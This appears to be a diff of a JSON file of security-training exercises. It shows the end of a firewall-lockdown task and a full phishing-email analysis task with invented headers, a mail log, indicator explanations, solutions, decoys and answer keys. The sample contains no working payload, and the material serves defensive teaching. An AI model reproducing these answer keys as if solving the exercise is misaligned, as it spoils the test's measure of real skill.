+         "proto": "tcp",
+         "source": "any"
+        },
+        "type": "add_rule"
+       },
+       {
+        "rule": {
+         "action": "allow",
+         "port": 22,
+         "proto": "tcp",
+         "source": "10.0.10.0/24"
+        },
+        "type": "add_rule"
+       },
+       {
+        "checkpoint": "default-policy",
+        "type": "answer",
+        "value": "deny"
+       }
+      ],
+      "name": "Default deny, then allow what is needed"
+     },
+     {
+      "actions": [
+       {
+        "index": 0,
+        "type": "remove_rule"
+       },
+       {
+        "rule": {
+         "action": "allow",
+         "port": 443,
+         "proto": "tcp",
+         "source": "any"
+        },
+        "type": "add_rule"
+       },
+       {
+        "rule": {
+         "action": "allow",
+         "port": 22,
+         "proto": "tcp",
+         "source": "10.0.10.0/24"
+        },
+        "type": "add_rule"
+       },
+       {
+        "rule": {
+         "action": "deny",
+         "proto": "any",
+         "source": "any"
+        },
+        "type": "add_rule"
+       },
+       {
+        "checkpoint": "default-policy",
+        "type": "answer",
+        "value": "deny"
+       }
+      ],
+      "name": "Keep default allow, finish with a deny-all rule"
+     }
+    ]
+   },
+   "status": "published",
+   "summary": "Turn a permissive rule list into one that serves the website, keeps SSH for admins only and refuses everything else.",
+   "title": "Lock down a web server's firewall",
+   "updated_by": null
+  },
+  {
+   "briefing": "A message reached a mailbox at **corp.test** and was reported. You are on the mail-security team: decide from the technical evidence whether the sender is who the `From` line says, and what to block.\n\nYou have three pieces of evidence: the **raw message** and **what the mail client displays** (two views of the same message), and the **mail server's log** from when it arrived. Everything is plain text. Nothing in it is a working link, and nothing is loaded or run.\n\n1. Mark the lines that are evidence: authentication results, header mismatches, where a link really goes, what an attachment really is. Click a line, or move to it with the arrow keys and press Space or Enter. Each piece of evidence has a limit on marks, and marking everything will not pass.\n2. Give your verdict and the response, and cite the evidence you marked.\n\nAll names, addresses and domains here are invented.",
+   "difficulty": 1,
+   "domain": "security-fundamentals",
+   "engine": "evidence-review",
+   "estimated_minutes": 15,
+   "is_archived": 0,
+   "lesson": null,
+   "lock_version": 1,
+   "position": 4,
+   "provider": "simulated",
+   "scenario": {
+    "artifacts": [
+     {
+      "id": "message",
+      "max_marks": 12,
+      "title": "The message",
+      "views": [
+       {
+        "id": "raw",
+        "label": "Raw message",
+        "lines": [
+         "Return-Path: \u003cbounce@accounts-verify.example.net\u003e",
+         "Received: from mail-gw.example.net (mail-gw.example.net [198.51.100.45]) by mx.corp.test with ESMTP; Wed, 18 Nov 2026 03:12:03 +0000",
+         "Received: from [10.14.2.7] (unknown [192.0.2.80]) by mail-gw.example.net with ESMTPSA; Wed, 18 Nov 2026 03:11:52 +0000",
+         "Authentication-Results: mx.corp.test; spf=pass smtp.mailfrom=accounts-verify.example.net; dkim=none; dmarc=fail header.from=larkfield.example",
+         "From: \"Larkfield Savings Support\" \u003csupport@larkfield.example\u003e",
+         "Reply-To: \u003crecover-account@larkfield-secure.example.net\u003e",
+         "To: \u003ca.nguyen@corp.test\u003e",
+         "Subject: Statement available",
+         "Date: Wed, 18 Nov 2026 03:11:52 +0000",
+         "Message-ID: \u003c7f3c19a2@mail-gw.example.net\u003e",
+         "X-Mailer: BulkSend 2.1",
+         "MIME-Version: 1.0",
+         "Content-Type: multipart/mixed; boundary=\"b1\"",
+         "--b1",
+         "Content-Type: text/html; name=\"statement-4821.pdf.html\"",
+         "Content-Disposition: attachment; filename=\"statement-4821.pdf.html\""
+        ]
+       },
+       {
+        "id": "client",
+        "label": "What the mail client displays",
+        "lines": [
+         "Display name: Larkfield Savings Support",
+         "Address: support@larkfield.example",
+         "Attachment: statement-4821.pdf.html (shown with a PDF icon)",
+         "Link text: www.larkfield.example/statements",
+         "Link target: https://larkfield-secure.example.net/statements?id=a81f3c",
+         "Footer: Larkfield Savings Customer Care"
+        ]
+       }
+      ]
+     },
+     {
+      "id": "mail-log",
+      "max_marks": 6,
+      "title": "Mail server log",
+      "views": [
+       {
+        "id": "log",
+        "label": "mx.corp.test, 03:11 to 03:12",
+        "lines": [
+         "03:11:58 mx postfix/smtpd[411]: connect from mail-gw.example.net[198.51.100.45]",
+         "03:11:59 mx opendmarc[412]: 4F2A1: larkfield.example fail (SPF not aligned, no DKIM), policy none",
+         "03:12:00 mx postfix/smtpd[411]: 4F2A1: client=mail-gw.example.net[198.51.100.45]",
+         "03:12:01 mx postfix/cleanup[415]: 4F2A1: message-id=\u003c7f3c19a2@mail-gw.example.net\u003e",
+         "03:12:01 mx rspamd[420]: 4F2A1: score=4.9 (threshold 8.0, not rejected), symbols: DMARC_POLICY_NONE_FAIL, NO_DKIM, DOUBLE_EXT_ATTACHMENT",
+         "03:12:02 mx postfix/qmgr[416]: 4F2A1: from=\u003cbounce@accounts-verify.example.net\u003e, size=5128, nrcpt=1",
+         "03:12:03 mx postfix/local[418]: 4F2A1: to=\u003ca.nguyen@corp.test\u003e, status=sent (delivered to mailbox)",
+         "03:12:04 mx postfix/smtpd[411]: disconnect from mail-gw.example.net[198.51.100.45]"
+        ]
+       }
+      ]
+     }
+    ],
+    "checkpoints": [
+     {
+      "hint": "Look at the authentication results, a header that disagrees with From, where the link really goes, and what the attachment really is.",
+      "id": "mark-evidence",
+      "indicators": [
+       "dmarc-fail",
+       "reply-to-differs",
+       "link-target",
+       "attachment-name"
+      ],
+      "kind": "findings",
+      "title": "Mark the lines that show the sender is not who the From line says."
+     },
+     {
+      "answers": [
+       "larkfield-secure.example.net"
+      ],
+      "hint": "Read the link target, not the link text.",
+      "id": "real-domain",
+      "kind": "answer",
+      "title": "Which domain does the link really point to?"
+     },
+     {
+      "answer": "spoofed-sender",
+      "evidence": [
+       "message:raw:4",
+       "message:raw:6",
+       "message:client:5",
+       "message:raw:15",
+       "mail-log:log:2"
+      ],
+      "explanation": "The sender cannot be authenticated as larkfield.example: DMARC fails on alignment, the Reply-To and the link target are on a look-alike domain, and the attachment is HTML named as a PDF. That is a spoofed sender, not a broken record or a compromised mailbox (the mail did not come from that domain's hosts). Block accounts-verify.example.net, larkfield-secure.example.net and 198.51.100.45 at the gateway, and quarantine matching messages.",
+      "id": "verdict",
+      "kind": "conclusion",
+      "max_cited": 4,
+      "min_cited": 2,
+      "options": [
+       {
+        "id": "allow-list",
+        "text": "Legitimate bulk mail: allow-list the sending IP address"
+       },
+       {
+        "id": "spoofed-sender",
+        "text": "Spoofed sender: block the look-alike domains and the sending host, quarantine matching messages"
+       },
+       {
+        "id": "fix-spf",
+        "text": "A real sender with a broken record: ask them to add the host to their SPF record"
+       },
+       {
+        "id": "compromised",
+        "text": "A compromised mailbox at larkfield.example: have its password reset"
+       }
+      ],
+      "question": "What is the verdict, and what do you do?",
+      "title": "Give your verdict and response, and cite the evidence behind it."
+     }
+    ],
+    "indicators": [
+     {
+      "explanation": "SPF passed, but for accounts-verify.example.net, the Return-Path domain, not for larkfield.example in the From header. With no DKIM signature, neither mechanism aligns with the From domain, so DMARC fails. The log records the failure, but the policy for this check is none, so the message was still accepted.",
+      "id": "dmarc-fail",
+      "lines": [
+       {
+        "artifact": "message",
+        "line": 4,
+        "view": "raw"
+       },
+       {
+        "artifact": "mail-log",
+        "line": 2,
+        "view": "log"
+       }
+      ],
+      "title": "DMARC fails on alignment"
+     },
+     {
+      "explanation": "Replies would go to larkfield-secure.example.net, a look-alike of the From domain larkfield.example. A Reply-To on a different domain than From is a common sign of a forged header.",
+      "id": "reply-to-differs",
+      "lines": [
+       {
+        "artifact": "message",
+        "line": 6,
+        "view": "raw"
+       }
+      ],
+      "title": "Reply-To is a look-alike domain"
+     },
+     {
+      "explanation": "The client shows the link text www.larkfield.example/statements, but the href points at larkfield-secure.example.net. The domain in the href decides where the request goes, whatever the text says.",
+      "id": "link-target",
+      "lines": [
+       {
+        "artifact": "message",
+        "line": 5,
+        "view": "client"
+       },
+       {
+        "artifact": "message",
+        "line": 4,
+        "view": "client"
+       }
+      ],
+      "title": "The link text and the link target differ"
+     },
+     {
+      "explanation": "statement-4821.pdf.html ends in .html: the declared type is text/html, which a browser opens and runs, although the client draws a PDF icon. Check the real extension and the declared Content-Type, not the icon.",
+      "id": "attachment-name",
+      "lines": [
+       {
+        "artifact": "message",
+        "line": 15,
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 16,
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 3,
+        "view": "client"
+       }
+      ],
+      "title": "The attachment has a double extension"
+     },
+     {
+      "explanation": "The earliest Received header shows the message entering mail-gw.example.net from 192.0.2.80 over an authenticated submission, an address with no link to larkfield.example. Only the hop your own server recorded (198.51.100.45) is trustworthy, and it is not that domain's mail host either.",
+      "id": "origin-host",
+      "lines": [
+       {
+        "artifact": "message",
+        "line": 3,
+        "view": "raw"
+       }
+      ],
+      "title": "The first hop is an unrelated client address (a bonus find)"
+     },
+     {
+      "explanation": "rspamd flagged DMARC_POLICY_NONE_FAIL, NO_DKIM and DOUBLE_EXT_ATTACHMENT, but the score of 4.9 was under the threshold of 8.0, so the message was delivered. A response is to raise the weight of these symbols or to reject on a DMARC fail for this domain.",
+      "id": "delivered-anyway",
+      "lines": [
+       {
+        "artifact": "mail-log",
+        "line": 5,
+        "view": "log"
+       },
+       {
+        "artifact": "mail-log",
+        "line": 7,
+        "view": "log"
+       }
+      ],
+      "title": "The filter scored it below the threshold and delivered it (a bonus find)"
+     }
+    ]
+   },
+   "scenario_version": 1,
+   "slug": "spot-the-phishing-email",
+   "solutions": {
+    "decoys": [
+     {
+      "actions": [
+       {
+        "artifact": "message",
+        "line": 1,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 2,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 3,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 4,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 5,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 6,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 7,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 8,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 9,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 10,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 11,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 12,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 13,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 14,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 15,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 16,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 1,
+        "on": true,
+        "type": "mark",
+        "view": "client"
+       },
+       {
+        "artifact": "message",
+        "line": 2,
+        "on": true,
+        "type": "mark",
+        "view": "client"
+       },
+       {
+        "artifact": "message",
+        "line": 3,
+        "on": true,
+        "type": "mark",
+        "view": "client"
+       },
+       {
+        "artifact": "message",
+        "line": 4,
+        "on": true,
+        "type": "mark",
+        "view": "client"
+       },
+       {
+        "artifact": "message",
+        "line": 5,
+        "on": true,
+        "type": "mark",
+        "view": "client"
+       },
+       {
+        "artifact": "message",
+        "line": 6,
+        "on": true,
+        "type": "mark",
+        "view": "client"
+       },
+       {
+        "artifact": "mail-log",
+        "line": 1,
+        "on": true,
+        "type": "mark",
+        "view": "log"
+       },
+       {
+        "artifact": "mail-log",
+        "line": 2,
+        "on": true,
+        "type": "mark",
+        "view": "log"
+       },
+       {
+        "artifact": "mail-log",
+        "line": 3,
+        "on": true,
+        "type": "mark",
+        "view": "log"
+       },
+       {
+        "artifact": "mail-log",
+        "line": 4,
+        "on": true,
+        "type": "mark",
+        "view": "log"
+       },
+       {
+        "artifact": "mail-log",
+        "line": 5,
+        "on": true,
+        "type": "mark",
+        "view": "log"
+       },
+       {
+        "artifact": "mail-log",
+        "line": 6,
+        "on": true,
+        "type": "mark",
+        "view": "log"
+       },
+       {
+        "artifact": "mail-log",
+        "line": 7,
+        "on": true,
+        "type": "mark",
+        "view": "log"
+       },
+       {
+        "artifact": "mail-log",
+        "line": 8,
+        "on": true,
+        "type": "mark",
+        "view": "log"
+       },
+       {
+        "checkpoint": "real-domain",
+        "type": "answer",
+        "value": "larkfield-secure.example.net"
+       },
+       {
+        "checkpoint": "verdict",
+        "cited": [
+         "message:raw:4",
+         "message:raw:6"
+        ],
+        "option": "spoofed-sender",
+        "type": "conclude"
+       }
+      ],
+      "name": "Mark every line"
+     },
+     {
+      "actions": [
+       {
+        "artifact": "message",
+        "line": 11,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 8,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 6,
+        "on": true,
+        "type": "mark",
+        "view": "client"
+       },
+       {
+        "checkpoint": "real-domain",
+        "type": "answer",
+        "value": "larkfield-secure.example.net"
+       },
+       {
+        "checkpoint": "verdict",
+        "cited": [
+         "message:raw:8",
+         "message:client:6"
+        ],
+        "option": "spoofed-sender",
+        "type": "conclude"
+       }
+      ],
+      "name": "Mark the headers that prove nothing"
+     }
+    ],
+    "solutions": [
+     {
+      "actions": [
+       {
+        "artifact": "message",
+        "line": 4,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 6,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 5,
+        "on": true,
+        "type": "mark",
+        "view": "client"
+       },
+       {
+        "artifact": "message",
+        "line": 15,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "checkpoint": "real-domain",
+        "type": "answer",
+        "value": "larkfield-secure.example.net"
+       },
+       {
+        "checkpoint": "verdict",
+        "cited": [
+         "message:raw:4",
+         "message:raw:6",
+         "message:client:5"
+        ],
+        "option": "spoofed-sender",
+        "type": "conclude"
+       }
+      ],
+      "name": "Mark the four required signs, then conclude"
+     },
+     {
+      "actions": [
+       {
+        "artifact": "mail-log",
+        "line": 2,
+        "on": true,
+        "type": "mark",
+        "view": "log"
+       },
+       {
+        "artifact": "message",
+        "line": 6,
+        "on": true,
+        "type": "mark",
+        "view": "raw"
+       },
+       {
+        "artifact": "message",
+        "line": 4,
+        "on": true,
+        "type": "mark",
+        "view": "client"
+       },
+       {
+        "artifact": "message",
+        "line": 3,
+        "on": true,
+        "type": "mark",
+        "view": "client"
+       },
+       {
+        "checkpoint": "real-domain",
+        "type": "answer",
+        "value": "larkfield-secure.example.net"
+       },
+       {
+        "checkpoint": "verdict",
+        "cited": [
+         "mail-log:log:2",
+         "message:raw:6"
+        ],
+        "option": "spoofed-sender",
+        "type": "conclude"
+       }
+      ],
+      "name": "Use the log and the client view"
+     }
+    ]
+   },
+   "status": "published",
+   "summary": "Read a reported message's raw headers, what the mail client displays and the mail server's log, mark the technical evidence, and give a verdict and a response.",
+   "title": "Trace a forged email",
+   "updated_by": null
+  }
+ ],
  "lesson_architectures": [
   {
    "architecture": {
